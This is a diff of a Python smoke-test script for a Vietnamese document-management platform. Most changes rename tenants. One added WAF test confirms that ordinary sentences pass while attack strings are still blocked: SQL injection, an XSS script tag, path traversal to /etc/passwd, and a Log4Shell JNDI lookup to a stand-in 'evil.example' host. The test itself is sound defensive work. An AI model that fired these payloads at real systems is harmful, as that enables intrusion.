@@ -23,7 +23,7 @@ viên soạn công văn trả lời, xem trước → trình → tổ trưởng 
 mã QR; người ngoài tra mã và băm ở cổng xác thực không cần đăng nhập. Ký số (F4.5, chỉ minh họa): bản phát hành ký
 PAdES bằng khóa của đơn vị trong két OpenBao, cổng xác thực cho biết ai ký; pyHanko trong svc-files báo hợp lệ, phát
 hiện lớp sửa thêm sau khi ký và một bit bị lật (két khởi tạo trước F4.5 chưa có PKI nội bộ thì bỏ qua).
-Liên thông: công văn gửi Khoa Kinh tế trong hệ
+Liên thông: công văn gửi Trường Kinh tế trong hệ
 thống thành văn bản đến của bên nhận, cùng bản phát hành. Đọc văn bản đến (F4.1): tác tử moc-doc-reader đọc lớp chữ
 PDF văn thư vừa tải lên, gợi ý số ký hiệu, ngày ban hành, loại; tệp hạn chế không bị đọc, đơn vị khác không gọi được,
 mỗi lần đọc một dòng sổ kiểm toán (không OCR ở đây — make demo-doc-van-ban thử cả ảnh). Hỏi đáp (F4.2): trợ lý
@@ -75,7 +75,7 @@ from moc_env import (EICAR, ENV, INCREMENTAL_EDIT, PUBLIC_URL, REALM, ROOT, USER
 
 DEPT_DT = "5cc372aa-304d-4574-896c-4f3e781a2ce7"
 DEPT_KTPM = "7ee31261-b14c-4c42-8e1b-9a7e99935412"
-TENANT_KT = "318da474-60d6-4a90-aa7f-928b31b8fc59"     # Khoa Kinh tế (seed/tenants.sql)
+TENANT_KT = "318da474-60d6-4a90-aa7f-928b31b8fc59"     # Trường Kinh tế (seed/tenants.sql)
 
 passed = 0
 
@@ -420,6 +420,43 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
             status, _, _ = waf_call("GET", "/api/search?" + urllib.parse.urlencode({"q": text}), None, clerk.auth)
             status != 403 or fail(f"WAF chặn nhầm ô Tìm kiếm ({label}): HTTP 403")
     ok(f"chữ thật từng bị chặn nhầm qua WAF ở nội dung dự thảo và ô Tìm kiếm: {', '.join(samples)}")
+    # #260 (loại trừ 15, 16): câu tự viết từng bị 931100, 931120 chặn ở Cơ quan ban hành (receiveIncoming $d, kiểm
+    # trùng $issuer_name) và Nơi nhận (soạn $o, sửa $set; dòng đầu, dòng thứ 50) — lượt dò "sau sửa 5" của README
+
+    def via(key: str, text: str) -> int:
+        """text ở khóa biến json.variables.<key> (số là vị trí trong mảng); không token: qua WAF thì cổng trả 401."""
+        def nest(parts: list[str]) -> object:
+            if not parts:
+                return text
+            if parts[0].isdigit():
+                return ["Như trên;"] * int(parts[0]) + [nest(parts[1:])]
+            return {parts[0]: nest(parts[1:])}
+        body = json.dumps({"query": "query { __typename }", "variables": nest(key.split("."))}).encode()
+        return waf_call("POST", "/v1/graphql", body, {"Content-Type": "application/json"})[0]
+
+    written = ["http://192.168.1.10:8080/van-ban/12", "https://10.0.0.5/tai-lieu/bien-ban.pdf",
+               "File kế hoạch thi học kỳ I đã gửi chưa?", "File đính kèm ở đâu?", "file scan bản gốc có không?",
+               "HTTPS là gì?", "Ftp của phòng còn dùng được không?",
+               "https://signet.htechcs.com/van-ban/12 đã ký chưa?", "Http://10.0.0.5/van-ban/12 đã duyệt chưa?",
+               "Ftp://10.0.0.5/van-ban/12",
+               "File này cần trình ký trước ngày 30/10, đồng chí xem giúp?"]
+    shorts = ["d.issuer_name", "issuer_name", "o.recipients.0", "o.recipients.49", "set.recipients.0",
+              "set.recipients.49"]
+    blocked = [f"{key}: {text}" for key in shorts for text in written if via(key, text) == 403]
+    not blocked or fail(f"WAF chặn nhầm Cơ quan ban hành, Nơi nhận (#260): {blocked[:3]}")
+    ok(f"Cơ quan ban hành, Nơi nhận qua WAF với {len(written)} câu từng bị 931100, 931120 chặn (#260)")
+    # Tải tấn công trên chính các khóa đó và khóa gần giống — kể cả dòng thứ 51 của Nơi nhận — vẫn 403; câu URL ở
+    # khóa gần giống cũng vẫn 403 (loại trừ không lan ra khóa khác)
+    near = ["d.issuer", "x.issuer_name", "d.issuer_name.x", "issuer", "o.recipient.0", "o.recipients.0.x",
+            "set.recipients.50"]
+    tries = [(key, text) for key in shorts + near
+             for text in (sqli, "<script>alert(1)</script>", "../../../etc/passwd", "/etc/passwd",
+                          "${jndi:ldap://evil.example/a}")]
+    tries += [(key, text) for key in near for text in (written[0], "HTTPS là gì?")]
+    passed = [f"{key}: {text}" for key, text in tries if via(key, text) != 403]
+    not passed or fail(f"WAF để lọt qua Cơ quan ban hành, Nơi nhận hay khóa gần giống (#260): {passed[:3]}")
+    ok(f"SQLi, XSS, duyệt thư mục, /etc/passwd, Log4Shell ở Cơ quan ban hành, Nơi nhận và {len(near)} khóa gần giống "
+       "vẫn 403; câu URL ở khóa gần giống vẫn 403")
 
 
 def main(argv: list[str] | None = None) -> None:
@@ -591,7 +628,7 @@ def main(argv: list[str] | None = None) -> None:
                                                         f"Ma kiem tra noi dung NOIDUNG{tag}"))
     ok(f"văn thư tải công văn lên, quét sạch ({file['sha256'][:12]}…)")
     incoming = {
-        "type_code": "CV", "symbol": f"123/ĐHCN-ĐT{tag}", "issuer_name": "Trường Đại học Công nghiệp",
+        "type_code": "CV", "symbol": f"123/ĐHCN-ĐT{tag}", "issuer_name": "Đại học Công nghiệp Hà Nội",
         "issued_on": datetime.now(timezone(timedelta(hours=7))).date().isoformat(), "urgency": "khan",   # giờ Việt Nam
         "summary": f"Về việc rà soát chương trình đào tạo năm học 2026–2027 (kiểm tra {tag})", "file_ids": [file["id"]],
     }
@@ -685,7 +722,7 @@ def main(argv: list[str] | None = None) -> None:
     print("Cách ly")
     seen = other_tenant.gql("query ($id: uuid!) { office_documents_by_pk(id: $id) { id } }", {"id": doc_id})
     seen["office_documents_by_pk"] is None or fail("đơn vị khác đọc được văn bản")
-    ok("văn thư Khoa Kinh tế không thấy văn bản của Khoa CNTT")
+    ok("văn thư Trường Kinh tế không thấy văn bản của Trường CNTT & TT")
     try:
         request("GET", f"{PUBLIC_URL}/api/files/{file['id']}", headers=other_tenant.auth)
         fail("đơn vị khác tải được tệp")
@@ -770,7 +807,7 @@ def main(argv: list[str] | None = None) -> None:
         signature or fail("két có CA nội bộ mà bản phát hành không có chữ ký số — xem nhật ký svc-files"
                           " (office.document.sign_failed, office.signing.disabled)")
         (signature.get("level"), signature.get("illustrative")) == ("PAdES-B-B", True) and signature.get("signed_at") \
-            and (signature.get("signer") or "").startswith("Khoa Công nghệ thông tin") \
+            and (signature.get("signer") or "").startswith("Trường Công nghệ thông tin và Truyền thông") \
             and "chỉ minh họa" in (signature.get("ca") or "") \
             and b"/ETSI.CAdES.detached" in released and byte_range_end(released) == len(released) \
             or fail(f"bản phát hành chưa có chữ ký PAdES phủ cả tệp, hoặc khối chữ ký ở cổng xác thực sai: {signature}")
@@ -835,14 +872,15 @@ def main(argv: list[str] | None = None) -> None:
             or fail(f"tải khóa ký mốc neo không cần token: HTTP {status}, chưa khớp khóa moc-anchor trong két")
         ok(f"tải khóa công khai ký mốc neo không cần token; vân tay sha256:{expected[:16]}… khớp khóa trong két")
 
-    # F3.12: công văn gửi Khoa Kinh tế trong hệ thống — phát hành xong thì văn thư bên nhận tự có văn bản đến kèm đúng
+    # F3.12: công văn gửi Trường Kinh tế trong hệ thống — phát hành xong thì văn thư bên nhận tự có văn bản đến kèm đúng
     # bản phát hành. svc-workflow chép ngay sau lần phát hành; trượt thì vòng đối soát nền làm lại
     print("Liên thông trong hệ thống")
     sent = staff.gql(
         "mutation ($o: office_documents_insert_input!) { insert_office_documents_one(object: $o) { id } }",
-        {"o": {"type_code": "CV", "recipients": ["Khoa Kinh tế"], "recipient_tenant_ids": [TENANT_KT],
+        {"o": {"type_code": "CV", "recipients": ["Trường Kinh tế"], "recipient_tenant_ids": [TENANT_KT],
                "summary": f"Về việc phối hợp tổ chức hội thảo khoa học liên khoa (kiểm tra {tag})",
-               "body": "Khoa Công nghệ thông tin đề nghị Khoa Kinh tế cử cán bộ tham gia ban tổ chức hội thảo."}},
+               "body": "Trường Công nghệ thông tin và Truyền thông đề nghị Trường Kinh tế cử cán bộ tham gia ban tổ "
+                       "chức hội thảo."}},
     )["insert_office_documents_one"]["id"]
     staff.gql("mutation ($d: uuid!, $s: String!) { submitOutgoing(documentId: $d, signerId: $s) { status } }",
               {"d": sent, "s": signer})
@@ -851,7 +889,7 @@ def main(argv: list[str] | None = None) -> None:
     clerk.complete(clerk.wait_task(sent, "vbdi.phatHanh"), "issue", {"is_public": False})
     source = clerk.gql("query ($id: uuid!) { office_documents_by_pk(id: $id) { status symbol content_sha256 } }",
                        {"id": sent})["office_documents_by_pk"]
-    source["status"] == "issued" or fail(f"công văn gửi Khoa Kinh tế chưa phát hành: {source}")
+    source["status"] == "issued" or fail(f"công văn gửi Trường Kinh tế chưa phát hành: {source}")
     sender = clerk.gql("{ core_tenants { name } }")["core_tenants"][0]["name"]
     arrived_q = """query ($s: uuid!) { office_documents(where: {source_id: {_eq: $s}}) { id direction status symbol
         issuer_name files { role file_id file { sha256 } } } }"""
@@ -859,21 +897,21 @@ def main(argv: list[str] | None = None) -> None:
     while not arrived and time.time() - started < 90:
         arrived = other_tenant.gql(arrived_q, {"s": sent})["office_documents"]
         arrived or time.sleep(2)
-    len(arrived) == 1 or fail(f"sau {time.time() - started:.0f} giây văn thư Khoa Kinh tế chưa có đúng một văn bản đến"
-                              f" từ công văn vừa phát hành: {arrived}")
+    len(arrived) == 1 or fail(f"sau {time.time() - started:.0f} giây văn thư Trường Kinh tế chưa có đúng một văn bản"
+                              f" đến từ công văn vừa phát hành: {arrived}")
     got = arrived[0]
     (got["direction"], got["status"], got["symbol"], got["issuer_name"]) == ("in", "received", source["symbol"], sender) \
         and [(f["role"], (f["file"] or {}).get("sha256")) for f in got["files"]] == [("main", source["content_sha256"])] \
         or fail(f"văn bản đến liên thông chưa đúng (cần received, cùng số ký hiệu, tệp chính cùng băm): {got}")
     seen = clerk.gql("query ($id: uuid!) { office_documents_by_pk(id: $id) { id } }", {"id": got["id"]})
-    seen["office_documents_by_pk"] is None or fail("Khoa CNTT đọc được văn bản đến của Khoa Kinh tế")
+    seen["office_documents_by_pk"] is None or fail("Trường CNTT & TT đọc được văn bản đến của Trường Kinh tế")
     try:
         request("GET", f"{PUBLIC_URL}/api/files/{got['files'][0]['file_id']}", headers=clerk.auth)
-        fail("Khoa CNTT tải được bản sao nằm trong kho của Khoa Kinh tế")
+        fail("Trường CNTT & TT tải được bản sao nằm trong kho của Trường Kinh tế")
     except HTTPError as exc:
         exc.status == 404 or fail(f"tải bản sao của đơn vị khác trả {exc.status}")
-    ok(f"công văn {source['symbol']} gửi Khoa Kinh tế: {time.time() - started:.0f} giây sau phát hành văn thư bên nhận có"
-       " văn bản đến (chờ vào sổ), tệp chính cùng SHA-256 bản phát hành; Khoa CNTT không đọc được văn bản, tệp bên nhận")
+    ok(f"công văn {source['symbol']} gửi Trường Kinh tế: {time.time() - started:.0f} giây sau phát hành văn thư bên nhận có"
+       " văn bản đến (chờ vào sổ), tệp chính cùng SHA-256 bản phát hành; Trường CNTT & TT không đọc được văn bản, tệp bên nhận")
 
     print("Tìm theo nội dung tệp PDF")
     # svc-files đọc lớp chữ ở vòng nền (MOC_TEXT_INTERVAL_S) rồi đồng bộ sang Meilisearch (MOC_SEARCH_SYNC_INTERVAL_S)
@@ -972,20 +1010,25 @@ def main(argv: list[str] | None = None) -> None:
        f" {time.time() - started:.0f} giây, svc-files trả lời trong {got.get('duration_ms')} ms)")
     # Câu chỉ có từ của riêng văn bản này: đơn vị khác không thấy gì, kể cả văn bản của mình có chữ "hạn", "ngày".
     # Chỉ tìm theo từ khóa (CI) thì không có nguồn nào. Tìm theo nghĩa (bản cài có mô hình nhúng) luôn trả vài đoạn gần
-    # nghĩa nhất trong văn bản người hỏi được xem (#360): khi đó chỉ đòi văn bản kia và chữ riêng của nó không có mặt
+    # nghĩa nhất trong văn bản người hỏi được xem (#360): khi đó chỉ đòi văn bản kia và chữ riêng của nó không có mặt.
+    # Không có căn cứ thì câu hỏi có thể vào lưới an toàn (#496): trả lời bằng lời giới thiệu, nguồn chỉ là mục hướng
+    # dẫn, không văn bản nào (#512)
     def withheld(got: dict, document_id: str, marker: str) -> bool:
         texts = [s.get("excerpt") or "" for s in got["sources"]] + [(got.get("answer") or {}).get("text") or ""]
+        intro = got.get("route") == "gioi_thieu" and all(s.get("document_id") is None for s in got["sources"])
         return not any(s.get("document_id") == document_id for s in got["sources"]) \
             and not any(marker.casefold() in t.casefold() for t in texts) \
-            and (got.get("semantic") is True or got["status"] == "no_evidence" and got["sources"] == [])
+            and (got.get("semantic") is True or got["status"] == "no_evidence" and got["sources"] == [] or intro)
 
     other = ask(other_tenant, f"TRANG2{tag} là gì?")
-    withheld(other, paged_id, f"TRANG2{tag}") or fail(f"văn thư Khoa Kinh tế hỏi ra văn bản của Khoa CNTT: {other}")
+    withheld(other, paged_id, f"TRANG2{tag}") \
+        or fail(f"văn thư Trường Kinh tế hỏi ra văn bản của Trường CNTT & TT: {other}")
     sealed_ask = ask(clerk, f"MATKIN{tag} là gì?")
     withheld(sealed_ask, secret_id, f"MATKIN{tag}") \
         or fail(f"hỏi nội dung văn bản hạn chế bằng chính người tạo vẫn có nguồn: {sealed_ask}")
-    ok(f"văn thư Khoa Kinh tế hỏi → {other['status']}, không có văn bản Khoa CNTT; nội dung văn bản hạn chế, hỏi bằng"
-       f" chính người tạo → {sealed_ask['status']}, không có văn bản đó (tìm theo nghĩa: {sealed_ask.get('semantic')})")
+    ok(f"văn thư Trường Kinh tế hỏi → {other['status']}, không có văn bản Trường CNTT & TT; nội dung văn bản hạn chế,"
+       f" hỏi bằng chính người tạo → {sealed_ask['status']}, không có văn bản đó (tìm theo nghĩa:"
+       f" {sealed_ask.get('semantic')})")
     rows = [r.split("|", 3) for r in sql(
         "select actor_kind, actor_id, entity, diff::text from core.audit_log where action = 'assistant.answered'"
         f" and id > {audit_before} order by id").splitlines()]
@@ -1114,7 +1157,7 @@ def main(argv: list[str] | None = None) -> None:
         or fail(f"tệp của văn bản hạn chế không bị chặn đọc: {read_status(clerk, sealed['id'])}")
     read_status(other_tenant, notice["id"]) == (404, "not_found") \
         or fail(f"văn thư đơn vị khác gọi đọc tệp: {read_status(other_tenant, notice['id'])}")
-    ok("tệp hạn chế không bị đọc (409 restricted); văn thư Khoa Kinh tế gọi đọc tệp của Khoa CNTT → 404")
+    ok("tệp hạn chế không bị đọc (409 restricted); văn thư Trường Kinh tế gọi đọc tệp của Trường CNTT & TT → 404")
     rows = director.gql("""query ($f: String!) { core_audit_log(where: {action: {_eq: "intake.suggested"},
         entity_id: {_eq: $f}}) { actor_id actor_kind overview } }""", {"f": notice["id"]})["core_audit_log"]
     [(r["actor_id"], r["actor_kind"]) for r in rows] == [("moc-doc-reader", "agent")] \
@@ -1520,10 +1563,13 @@ def main(argv: list[str] | None = None) -> None:
     # Prometheus thu /metrics của svc-files 15 giây một lần: mỗi thành phần khác `off` của /api/status có đúng một dòng
     # moc_component_up = 1. So với /api/status chứ không với một số cố định: smoke cũng chạy trên bản đang nâng cấp
     # (scripts/nang_cap.sh), cấu hình có thể khác. Ngay sau make up Prometheus có thể chưa thu lượt nào: chờ tới 60 giây
+    # Chỉ lấy chuỗi vừa thu (45 giây = 3 lượt): lùi bản thì Prometheus dừng trước khi đánh dấu hết hạn thành phần bản
+    # mới có mà bản cũ không có, truy vấn tức thời còn trả mẫu cũ đó 5 phút (#576)
+    component_up = 'moc_component_up{job="svc-files"}'
     for _ in range(12):
         board = call_json("GET", f"{PUBLIC_URL}/api/status")[0]
         expected = sorted(c["id"] for c in board["components"] if c["status"] != "off")
-        series = prometheus('moc_component_up{job="svc-files"}')
+        series = prometheus(f"{component_up} and (time() - timestamp({component_up}) < 45)")
         if sorted(s["metric"].get("component", "") for s in series) == expected \
                 and all(s["value"][1] == "1" for s in series):
             break
